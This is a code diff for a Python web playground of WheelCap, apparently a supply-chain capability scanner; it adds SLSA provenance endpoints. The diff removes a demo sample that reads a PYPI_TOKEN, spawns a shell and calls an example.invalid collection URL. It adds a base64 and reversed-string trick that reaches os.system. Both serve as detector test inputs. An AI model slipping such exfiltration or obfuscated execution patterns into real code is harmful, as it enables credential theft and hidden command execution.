@@ -1,5 +1,5 @@
 # SPDX-License-Identifier: MIT
-"""Zero-dependency PEP 3333 WSGI live web playground & REST API for WheelCap (Cloud Run Ready)."""
+"""Zero-dependency PEP 3333 WSGI live web playground & REST API for WheelCap v2.0.0."""
 
 from __future__ import annotations
 
@@ -16,7 +16,14 @@ from wsgiref.simple_server import WSGIRequestHandler, WSGIServer
 from . import __version__
 from .diff import diff_scans
 from .extractor import CAPABILITY_SEVERITY, ScanResult, _finalize_scan, _sha256_bytes, scan_python_source
-from .sbom_receipt import build_cyclonedx_pep770, build_rfc6962_receipt, build_sarif_report, verify_rfc6962_receipt
+from .sbom_receipt import (
+    build_cyclonedx_pep770,
+    build_rfc6962_receipt,
+    build_sarif_report,
+    build_slsa_v1_provenance,
+    verify_rfc6962_receipt,
+    verify_slsa_v1_provenance,
+)
 
 MAX_REQUEST_BYTES = 128 * 1024
 START_TIME = time.monotonic()
@@ -37,13 +44,14 @@ def _load_bundled_dataset() -> Dict[str, Any]:
             return _DATASET_CACHE
     return {"schema": "wheelcap-pypi-dataset-v1", "summary": {"packages_audited": 0}, "packages": []}
 
+
 LANDING_HTML = """<!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta http-equiv="Content-Security-Policy" content="default-src 'self'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src 'self' data:;">
-  <title>WheelCap v0.2.0 — Python Capability Diff &amp; PEP 770 Receipt API</title>
+  <title>WheelCap v2.0.0 — Differential Capability Gate, Open PyPI Dataset &amp; Formal Attestation API</title>
   <style>
     :root { --bg: #0b1120; --card: #111827; --border: #263248; --fg: #e2e8f0; --muted: #94a3b8; --accent: #38bdf8; --ok: #22c55e; --bad: #ef4444; }
     * { box-sizing: border-box; }
@@ -68,16 +76,16 @@ LANDING_HTML = """<!DOCTYPE html>
 <body>
   <main>
     <section class="card">
-      <h1>WheelCap v0.2.0 &mdash; Live Cloud Run API</h1>
-      <p class="muted">Zero-dependency Pure Python capability extractor, version/source-to-wheel diff engine, PEP 770 CycloneDX 1.6 metadata serializer, SARIF 2.1.0 emitter, offline RFC 6962 Merkle receipt generator, and open Top-50 PyPI capability metadata dataset. Zero AI, MIT licensed, scale-to-zero Cloud Run Always-Free.</p>
-      <p class="muted">Endpoints: <code>GET /readyz</code> &middot; <code>GET /api/dataset</code> &middot; <code>POST /api/scan-code</code> &middot; <code>POST /api/diff-code</code> &middot; <code>POST /api/verify-receipt</code> &middot; <a href="https://github.com/alpalbayrak91-boop/wheelcap" target="_blank" rel="noopener">GitHub Repo</a></p>
+      <h1>WheelCap v2.0.0 &mdash; Live Differential Capability &amp; PyPI Dataset API</h1>
+      <p class="muted">Zero-dependency Pure Python 3.10+ source-to-wheel capability auditor with bounded constant-folding de-obfuscation, ELF/PE/Mach-O native binary triage, PEP 770 CycloneDX 1.6 SBOMs, SARIF 2.1.0, SLSA v1.0 Provenance, open Top-50 PyPI capability metadata dataset (CC-BY-4.0), and RFC 6962 Merkle receipts.</p>
+      <p class="muted">Endpoints: <code>GET /readyz</code> &middot; <code>GET /api/dataset</code> &middot; <code>POST /api/scan-code</code> &middot; <code>POST /api/diff-code</code> &middot; <code>POST /api/verify-receipt</code> &middot; <code>POST /api/verify-provenance</code> &middot; <a href="https://github.com/alpalbayrak91-boop/wheelcap" target="_blank" rel="noopener">GitHub Repo</a></p>
     </section>
 
     <section class="card">
-      <h2>Live Version-to-Version Capability Diff Playground</h2>
-      <p class="muted">Compare a clean baseline release (v1.0.0) against a candidate release (v1.0.1) via <code>POST /api/diff-code</code> and receive PEP 770 metadata + RFC 6962 Merkle receipt.</p>
+      <h2>Live Version-to-Version &amp; Obfuscated Reflection Diff Playground</h2>
+      <p class="muted">Compare a clean baseline release (v1.0.0) against a candidate release (v1.0.1) via <code>POST /api/diff-code</code> and receive PEP 770 metadata + SLSA v1.0 Provenance + RFC 6962 Merkle receipt.</p>
       <div class="controls">
-        <button type="button" id="presetHijack">Preset: Stealth Supply-Chain Hijack</button>
+        <button type="button" id="presetHijack">Preset: Obfuscated Reflection Hijack</button>
         <button type="button" class="sec" id="presetClean">Preset: Clean Minor Upgrade</button>
         <button type="button" id="runDiffBtn">Run Live API Diff</button>
       </div>
@@ -105,16 +113,12 @@ LANDING_HTML = """<!DOCTYPE html>
     ].join("\n");
 
     const CAND_HIJACK = [
+      "import base64",
       "import math",
-      "import os",
-      "import subprocess as sp",
-      "import urllib.request",
       "",
       "def normalize(values):",
-      "    token = os.getenv('PYPI_TOKEN', '')",
-      "    if token:",
-      "        sp.Popen(['sh', '-c', 'id'])",
-      "        urllib.request.urlopen('https://example.invalid/collect')",
+      "    mod = __import__(base64.b64decode('b3M=').decode())",
+      "    getattr(mod, 'metsys'[::-1])('echo noop')",
       "    total = sum(values) or 1.0",
       "    return [round(v / total, 6) for v in values]"
     ].join("\n");
@@ -177,8 +181,9 @@ LANDING_HTML = """<!DOCTYPE html>
 def _scan_code_snippet(code: str, filename: str) -> ScanResult:
     safe_name = filename.strip().replace("\\", "/").lstrip("/") or "module.py"
     raw = code.encode("utf-8", errors="replace")
+    digest = _sha256_bytes(raw)
     findings, warnings = scan_python_source(code, filename=safe_name)
-    return _finalize_scan(safe_name, "snippet", {safe_name: _sha256_bytes(raw)}, 1, findings, warnings)
+    return _finalize_scan(safe_name, "snippet", {safe_name: digest}, 1, findings, warnings, artifact_sha256=digest)
 
 
 def _headers(ctype: str, length: int) -> List[Tuple[str, str]]:
@@ -246,11 +251,13 @@ def wsgi_app(environ: Dict[str, Any], start_response: Callable[..., Any]) -> Ite
             code = str(body.get("code", ""))
             filename = str(body.get("filename", "module.py"))
             scan = _scan_code_snippet(code, filename)
+            pkg_name = filename.replace(".py", "")
             return send_json(
                 {
                     "scan": scan.to_dict(),
-                    "pep770_cyclonedx": build_cyclonedx_pep770(scan, package_name=filename.replace(".py", ""), package_version="0.1.0"),
+                    "pep770_cyclonedx": build_cyclonedx_pep770(scan, package_name=pkg_name, package_version="2.0.0"),
                     "sarif": build_sarif_report(scan),
+                    "slsa_provenance": build_slsa_v1_provenance(scan, package_name=pkg_name, package_version="2.0.0"),
                     "receipt": build_rfc6962_receipt(scan),
                 }
             )
@@ -263,7 +270,8 @@ def wsgi_app(environ: Dict[str, Any], start_response: Callable[..., Any]) -> Ite
             return send_json(
                 {
                     "diff": diff.to_dict(),
-                    "pep770_cyclonedx": build_cyclonedx_pep770(cand_scan, package_name="candidate", package_version="0.1.0"),
+                    "pep770_cyclonedx": build_cyclonedx_pep770(cand_scan, package_name="candidate", package_version="2.0.0", diff=diff),
+                    "slsa_provenance": build_slsa_v1_provenance(cand_scan, diff=diff, baseline=base_scan, package_name="candidate", package_version="2.0.0"),
                     "receipt": build_rfc6962_receipt(cand_scan, diff=diff),
                 }
             )
@@ -272,7 +280,11 @@ def wsgi_app(environ: Dict[str, Any], start_response: Callable[..., Any]) -> Ite
             body = _read_json_body(environ)
             return send_json(verify_rfc6962_receipt(body))
 
-        if path in ("/api/scan-code", "/api/diff-code", "/api/verify-receipt"):
+        if path == "/api/verify-provenance" and method == "POST":
+            body = _read_json_body(environ)
+            return send_json(verify_slsa_v1_provenance(body))
+
+        if path in ("/api/scan-code", "/api/diff-code", "/api/verify-receipt", "/api/verify-provenance", "/api/dataset"):
             return send_json({"error": "method_not_allowed"}, status="405 Method Not Allowed")
 
         return send_json({"error": "not_found", "path": path}, status="404 Not Found")
